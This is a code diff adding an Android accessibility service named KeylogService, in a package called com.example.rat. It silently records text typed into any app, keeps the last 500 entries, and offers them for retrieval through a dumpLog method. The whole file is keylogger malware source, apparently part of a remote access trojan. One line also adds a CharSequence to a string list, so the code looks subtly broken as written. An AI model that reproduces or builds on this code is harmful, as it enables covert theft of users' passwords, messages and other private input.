@@ -1,0 +1,33 @@
+package com.example.rat;
+
+import android.accessibilityservice.AccessibilityService;
+import android.view.accessibility.AccessibilityEvent;
+import java.util.ArrayList;
+import java.util.List;
+
+public class KeylogService extends AccessibilityService {
+    private static final List<String> log = new ArrayList<>();
+
+    @Override
+    public void onAccessibilityEvent(AccessibilityEvent event) {
+        if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            CharSequence text = event.getText() != null ? event.getText().toString() : null;
+            if (text != null && text.length() > 0) {
+                synchronized (log) {
+                    log.add(text);
+                    if (log.size() > 500) log.remove(0);
+                }
+            }
+        }
+    }
+
+    public static String dumpLog() {
+        synchronized (log) {
+            StringBuilder sb = new StringBuilder();
+            for (String s : log) sb.append(s).append("\n");
+            return sb.toString();
+        }
+    }
+
+    @Override public void onInterrupt() {}
+}
